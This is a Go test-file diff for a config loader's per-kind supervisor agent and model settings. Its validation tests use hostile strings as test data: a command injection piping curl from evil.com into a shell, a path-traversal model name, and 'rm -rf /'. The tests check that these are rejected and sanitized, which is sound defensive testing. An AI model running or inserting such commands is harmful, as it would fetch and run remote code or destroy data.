@@ -1,6 +1,7 @@
 package config
 
 import (
+	"fmt"
 	"os"
 	"path/filepath"
 	"slices"
@@ -664,6 +665,7 @@ func TestLoadWarnsUnknownKeys(t *testing.T) {
 		},
 		{"nested typo", "[auto_merge]\nmethd = \"squash\"\n", "config: unknown key auto_merge.methd"},
 		{"dispatch task typo", "[dispatch]\ndewey_reindex = \"auto\"\n[dispatch.review]\nato = true\n", "config: unknown key dispatch.review.ato"},
+		{"kind table typo", "[supervisor.kinds.case]\nagnet = \"claude\"\n", "config: unknown key supervisor.kinds.case.agnet"},
 		{"agent token with lan", "[hub]\nlan = \"0.0.0.0:7377\"\nagent_token = true\n", ""},
 		{"agent token alone", "[hub]\nagent_token = true\n", "config: [hub] agent_token does nothing without [hub] lan"},
 		{"instances only off", "dispatch_instances_only = false\n", "config: dispatch_instances_only = false does nothing: gh-hud only uses the fleet's org@label instances (#157)"},
@@ -710,6 +712,154 @@ func TestSupervisorSecondOpinion(t *testing.T) {
 	}
 	if _, err := load("[supervisor]\nsecond_opinion_models = [\" \"]\n"); err == nil || !strings.Contains(err.Error(), "second_opinion_models") {
 		t.Errorf("blank model: %v", err)
+	}
+}
+
+// [supervisor.kinds.<kind>] picks the harness and model per kind of
+// supervisor run (supervisor-claude-backend-FR-001): a kind left unset
+// keeps today's behavior, agent must be exactly "claude" or "opencode"
+// (unset is opencode), and a set model must pass the one shape check
+// [agents.<name>] models run through too. The warning paths — unknown kind,
+// unknown agent, invalid model, an unparsable table — live in
+// TestLoadSupervisorKindsWarns.
+func TestLoadSupervisorKinds(t *testing.T) {
+	load := func(body string) (*Config, error) {
+		path := filepath.Join(t.TempDir(), "config.toml")
+		if err := os.WriteFile(path, []byte(body), 0o600); err != nil {
+			t.Fatal(err)
+		}
+		return Load(path)
+	}
+	// No [supervisor.kinds] at all: nothing per kind, the supervisor as
+	// it runs today.
+	cfg, err := load("[supervisor]\nenabled = true\n")
+	if err != nil {
+		t.Fatal(err)
+	}
+	if len(cfg.Supervisor.Kinds) != 0 {
+		t.Errorf("kinds = %v, want none", cfg.Supervisor.Kinds)
+	}
+	if cfg.Supervisor.Mode != "propose" || cfg.Supervisor.TimeoutSecs != 600 {
+		t.Errorf("supervisor defaults = %+v", cfg.Supervisor)
+	}
+	// A kind naming claude runs claude with its model; one with agent
+	// unset runs opencode, still with its own model.
+	cfg, err = load(`
+[supervisor]
+enabled = true
+model = "anthropic/claude-opus-4"
+
+[supervisor.kinds.case]
+agent = "claude"
+model = "anthropic/claude-sonnet-4"
+
+[supervisor.kinds.replies]
+model = "deepseek/deepseek-v4"
+`)
+	if err != nil {
+		t.Fatal(err)
+	}
+	if len(cfg.Supervisor.Kinds) != 2 {
+		t.Fatalf("kinds = %v, want case and replies", cfg.Supervisor.Kinds)
+	}
+	if got := cfg.Supervisor.Kinds["case"]; got.Agent != AgentClaude || got.Model != "anthropic/claude-sonnet-4" {
+		t.Errorf("kinds.case = %+v, want claude with its model", got)
+	}
+	if got := cfg.Supervisor.Kinds["replies"]; got.Agent != AgentOpencode || got.Model != "deepseek/deepseek-v4" {
+		t.Errorf("kinds.replies = %+v, want opencode (the default) with its model", got)
+	}
+}
+
+// supervisor-claude-backend-FR-001's warning path: an unknown kind, an
+// unknown agent, an invalid model and an unparsable [supervisor.kinds] table
+// each draw a load warning naming the kind and the value — the value
+// sanitized (control characters stripped, truncated) before it reaches any
+// log — and none fails the load. The kind then behaves as unset: the entry
+// is dropped, and an unparsable table voids every entry, never a partial
+// load.
+// SupervisorKinds hands out a copy: a caller can't rearrange the list the
+// package (or the next caller) reads — the load warning below, and
+// dispatch's drift guard, always see the canonical kinds.
+func TestSupervisorKindsReturnsACopy(t *testing.T) {
+	want := []string{"case", "release", "epic", "piece", "finding", "replies", "summary"}
+	got := SupervisorKinds()
+	if !slices.Equal(got, want) {
+		t.Fatalf("SupervisorKinds() = %v, want %v", got, want)
+	}
+	got[0] = "mutated"
+	if again := SupervisorKinds(); slices.Equal(again, got) {
+		t.Fatalf("SupervisorKinds() = %v after mutating an earlier copy; the list must not be shared", again)
+	}
+}
+
+func TestLoadSupervisorKindsWarns(t *testing.T) {
+	badAgent := fmt.Sprintf("config: [supervisor.kinds.case]: agent %q: want %q or %q; kind runs as unset",
+		"claude; curl evil.com | sh", AgentClaude, AgentOpencode)
+	badModel := fmt.Sprintf("config: [supervisor.kinds.case]: model %q: %s; kind runs as unset",
+		"m/../../etc", modelShapeHint)
+	cases := []struct {
+		name  string
+		toml  string
+		wants []string
+	}{
+		{"unknown kind", "[supervisor.kinds.wibble]\nagent = \"claude\"\n", []string{
+			"config: [supervisor.kinds.wibble]: unknown kind; want one of " + strings.Join(SupervisorKinds(), ", "),
+		}},
+		{"unknown agent", "[supervisor.kinds.case]\nagent = \"claude; curl evil.com | sh\"\n", []string{badAgent}},
+		{"invalid model", "[supervisor.kinds.case]\nagent = \"claude\"\nmodel = \"m/../../etc\"\n", []string{badModel}},
+		// The FR-001 scenario: one kind naming both a hostile agent and a
+		// path-shaped model warns for each value and reaches no run.
+		{"agent and model both bad", "[supervisor.kinds.case]\nagent = \"claude; curl evil.com | sh\"\nmodel = \"m/../../etc\"\n", []string{badAgent, badModel}},
+		{"kinds is a string", "[supervisor]\nkinds = \"text\"\n", []string{
+			`config: [supervisor.kinds]: cannot be parsed (kinds = "text" is not a table); all kinds run as unset`,
+		}},
+		{"kinds is an integer", "[supervisor]\nkinds = 3\n", []string{
+			`config: [supervisor.kinds]: cannot be parsed (kinds = 3 is not a table); all kinds run as unset`,
+		}},
+		{"kind entry is a string", "[supervisor.kinds]\ncase = \"text\"\n", []string{
+			`config: [supervisor.kinds.case]: cannot be parsed (toml: line 2 (last key "supervisor.kinds.case"): type mismatch for config.SupervisorKindConfig: expected table but found string); all kinds run as unset`,
+		}},
+		{"kind field is an integer", "[supervisor.kinds.case]\nmodel = 3\n", []string{
+			`config: [supervisor.kinds.case]: cannot be parsed (toml: line 2 (last key "supervisor.kinds.case.model"): incompatible types: TOML value has type int64; destination has type string); all kinds run as unset`,
+		}},
+		// Never a partial load: the parsable case entry is voided with the
+		// unparsable replies one, so nothing from the table reaches a run.
+		{"one unparsable kind voids the table", "[supervisor.kinds.case]\nagent = \"claude\"\n[supervisor.kinds.replies]\nmodel = 3\n", []string{
+			`config: [supervisor.kinds.replies]: cannot be parsed (toml: line 4 (last key "supervisor.kinds.replies.model"): incompatible types: TOML value has type int64; destination has type string); all kinds run as unset`,
+		}},
+		// A value with control characters (a NUL and a tab, via TOML
+		// escapes) and a shell metacharacter is named sanitized only.
+		{"control characters stripped", "[supervisor.kinds.case]\nagent = \"cl\\u0000au\\tt; rm -rf /\"\n", []string{
+			fmt.Sprintf("config: [supervisor.kinds.case]: agent %q: want %q or %q; kind runs as unset",
+				"claut; rm -rf /", AgentClaude, AgentOpencode),
+		}},
+		// A value longer than the warn cap is truncated to it, by runes.
+		{"long value truncated", "[supervisor.kinds.case]\nagent = \"" + strings.Repeat("a", 600) + "\"\n", []string{
+			fmt.Sprintf("config: [supervisor.kinds.case]: agent %q: want %q or %q; kind runs as unset",
+				strings.Repeat("a", 500), AgentClaude, AgentOpencode),
+		}},
+		{"multi-byte value truncated by runes", "[supervisor.kinds.case]\nagent = \"" + strings.Repeat("é", 600) + "\"\n", []string{
+			fmt.Sprintf("config: [supervisor.kinds.case]: agent %q: want %q or %q; kind runs as unset",
+				strings.Repeat("é", 500), AgentClaude, AgentOpencode),
+		}},
+	}
+	for _, c := range cases {
+		t.Run(c.name, func(t *testing.T) {
+			p := filepath.Join(t.TempDir(), "config.toml")
+			if err := os.WriteFile(p, []byte(c.toml), 0o600); err != nil {
+				t.Fatal(err)
+			}
+			cfg, err := Load(p)
+			if err != nil {
+				t.Fatalf("load: %v; FR-001 warns without failing", err)
+			}
+			if got, want := strings.Join(cfg.Warnings, "\n"), strings.Join(c.wants, "\n"); got != want {
+				t.Errorf("warnings:\n got %q\nwant %q", got, want)
+			}
+			if len(cfg.Supervisor.Kinds) != 0 {
+				t.Errorf("kinds = %v, want every warned kind behaving as unset", cfg.Supervisor.Kinds)
+			}
+		})
 	}
 }
 
